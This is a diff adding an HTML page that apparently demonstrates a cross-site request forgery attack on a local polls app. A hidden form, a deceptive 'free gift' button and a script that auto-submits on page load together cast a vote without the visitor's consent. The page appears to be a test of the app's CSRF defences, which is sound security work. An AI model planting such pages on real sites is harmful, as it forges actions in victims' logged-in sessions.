@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF Attack Demo</title>
+</head>
+<body>
+    <h1>Innocent Looking Page</h1>
+    <p>Click the button below for a "Free Gift"!</p>
+    
+    <!-- Hidden CSRF attack against voting -->
+    <form action="http://localhost:8020/polls/1/vote/" method="POST" style="display: none;" id="csrf-form">
+        <input type="hidden" name="choice" value="1">
+    </form>
+    
+    <button onclick="document.getElementById('csrf-form').submit();">
+        🎁 Claim Free Gift!
+    </button>
+    
+    <!-- Auto-submit version -->
+    <script>
+        // Auto-executes when page loads
+        setTimeout(() => {
+            document.getElementById('csrf-form').submit();
+            alert('CSRF Attack Executed! Vote submitted without user consent.');
+        }, 2000);
+    </script>
+</body>
+</html>
